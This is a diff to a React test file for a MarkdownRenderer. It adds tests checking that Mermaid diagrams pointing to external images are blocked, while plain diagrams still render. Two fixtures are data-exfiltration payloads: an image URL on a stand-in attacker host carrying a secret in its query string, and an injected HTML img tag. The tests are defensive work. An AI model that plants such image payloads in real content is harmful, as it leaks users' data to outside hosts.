@@ -130,6 +130,22 @@ describe("MarkdownRenderer external images", () => {
     expect(container.querySelector("a")).toBeNull();
   });
 
+  it.each([
+    'flowchart TD\n  A@{ img: "https://attacker.example/leak.png?d=secret" }',
+    "flowchart TD\n  A[\"<img src='//attacker.example/leak.png'>\"]",
+  ])("shows a diagram naming an external address as source: %s", (diagram) => {
+    act(() => root.render(<MarkdownRenderer text={"```mermaid\n" + diagram + "\n```"} externalImagesAsLinks />));
+    expect(container.querySelector("[data-mermaid-block]")).toBeNull();
+    expect(container.textContent).toContain("attacker.example");
+  });
+
+  it("still renders a diagram without external addresses", () => {
+    act(() =>
+      root.render(<MarkdownRenderer text={"```mermaid\nflowchart TD\n  A --> B\n```"} externalImagesAsLinks />),
+    );
+    expect(container.querySelector("[data-mermaid-block]")).not.toBeNull();
+  });
+
   it("keeps external images as images by default", () => {
     act(() => root.render(<MarkdownRenderer text="![x](https://example.com/x.png)" />));
     expect(container.querySelector("img")?.getAttribute("src")).toBe("https://example.com/x.png");
